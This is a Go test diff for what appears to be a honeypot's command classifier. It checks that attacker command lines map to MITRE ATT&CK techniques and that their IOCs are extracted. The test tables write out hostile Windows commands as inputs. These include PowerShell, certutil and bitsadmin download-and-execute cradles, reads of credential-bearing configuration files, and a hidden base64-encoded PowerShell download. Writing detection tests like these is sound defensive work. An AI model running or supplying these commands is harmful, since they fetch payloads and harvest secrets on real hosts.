@@ -3,6 +3,7 @@ package core
 import (
 	"bufio"
 	"bytes"
+	"encoding/base64"
 	"encoding/json"
 	"net"
 	"os"
@@ -12,6 +13,8 @@ import (
 	"sync"
 	"testing"
 	"time"
+
+	"labrea/internal/winshell"
 )
 
 // intelLog is telemetry the server writes while the test reads it.
@@ -62,6 +65,21 @@ func TestCmdTechniques(t *testing.T) {
 		{`powershell Invoke-WebRequest -Uri https://www.example.com/a -OutFile a`, []string{"T1105"}},
 		{`C:\Windows\System32\curl.exe -o a.exe http://198.51.100.7/a.exe`, []string{"T1105"}},
 		{`whoami & systeminfo & ipconfig /all & TASKLIST.EXE`, []string{"T1016", "T1033", "T1057", "T1082"}},
+		// Windows find is a text filter, not a file search; Linux find with a quoted path still is
+		{`netstat -ano | find "LISTENING"`, []string{"T1049"}},
+		{`tasklist /v | find /i "w3wp"`, []string{"T1057"}},
+		{`find "$HOME" -name '*.pem'`, []string{"T1083"}},
+		{`type C:\inetpub\wwwroot\web.config`, []string{"T1552.001"}},
+		{`type C:\Windows\System32\inetsrv\config\applicationHost.config`, []string{"T1552.001"}},
+		{`dir C:\Windows\Panther\Unattend.xml C:\Windows\System32\sysprep\sysprep.inf`, []string{"T1552.001"}},
+		{`findstr /s /i password C:\inetpub\*.config`, []string{"T1552.001"}},
+		{`powershell -c "gci C:\ -r | Select-String -Pattern secret"`, []string{"T1552.001"}},
+		{`powershell -c "irm http://198.51.100.7/a.ps1 | iex"`, []string{"T1105"}},
+		{`powershell Start-BitsTransfer -Source http://198.51.100.7/a.exe -Destination a.exe`, []string{"T1105"}},
+		{`powershell -c "wget http://198.51.100.7/a.exe -OutFile a.exe"`, []string{"T1105"}},
+		{`powershell iex(irm http://198.51.100.7/a)`, []string{"T1105"}},
+		{`bitsadmin /addfile j http://198.51.100.7/a.exe C:\Windows\Temp\a.exe`, []string{"T1105"}},
+		{`certutil -verifyctl -f -split http://198.51.100.7/a.exe`, []string{"T1105"}},
 	} {
 		if got := cmdTechniques(c.in); !slices.Equal(got, c.want) {
 			t.Errorf("%s: %q, want %q", c.in, got, c.want)
@@ -76,6 +94,38 @@ func TestCmdTechniques(t *testing.T) {
 		if _, ok := techniques[r.id]; !ok {
 			t.Errorf("%s is not in the technique table", r.id)
 		}
+	}
+}
+
+// A NemesIIS command line that runs powershell -enc carries its command as base64 of UTF-16LE:
+// the decoded command gives its URL as IOCs and its download as T1105.
+func TestEncodedPowerShellIntel(t *testing.T) {
+	s := load(t)
+	s.T.IOC, _ = LoadIOCs("", s.P)
+	a, _ := s.T.Resolve(nil, "ua:x|192.0.2.61")
+	var le []byte
+	for _, c := range []byte("iwr http://198.51.100.7:8090/a.exe -OutFile C:\\Windows\\Temp\\a.exe") {
+		le = append(le, c, 0)
+	}
+	ids := s.textIntel(a, "web", "process", "powershell -nop -w hidden -enc "+base64.StdEncoding.EncodeToString(le), true)
+	if !slices.Contains(ids, "T1105") {
+		t.Errorf("techniques: %q", ids)
+	}
+	store := s.T.IOC
+	store.mu.Lock()
+	addr, origin := store.obs["addr\x00198.51.100.7:8090"] != nil, store.obs["url\x00http://198.51.100.7:8090/"] != nil
+	store.mu.Unlock()
+	if !addr || !origin {
+		t.Errorf("IOCs: addr %v, url %v", addr, origin)
+	}
+	// NemesIIS code that downloads by itself, with no process, shows T1105 too
+	code := `Dim w As New Net.WebClient()` + "\n" + `w.DownloadFile("http://198.51.100.8/b.exe", "C:\Windows\Temp\b.exe")`
+	pl := &Plugin{Name: "iis-nemesiis"}
+	if ids := s.vbIntel(a, pl, "nemesiis.command", "web", &winshell.InjectRequest{}, &winshell.InjectResponse{Code: code}); !slices.Contains(ids, "T1105") {
+		t.Errorf("the code's own download: %q", ids)
+	}
+	if ids := s.vbIntel(a, pl, "nemesiis.command", "web", &winshell.InjectRequest{}, &winshell.InjectResponse{Code: `Response.Write("http://198.51.100.8/")`}); len(ids) != 0 {
+		t.Errorf("a URL with no download: %q", ids)
 	}
 }
 
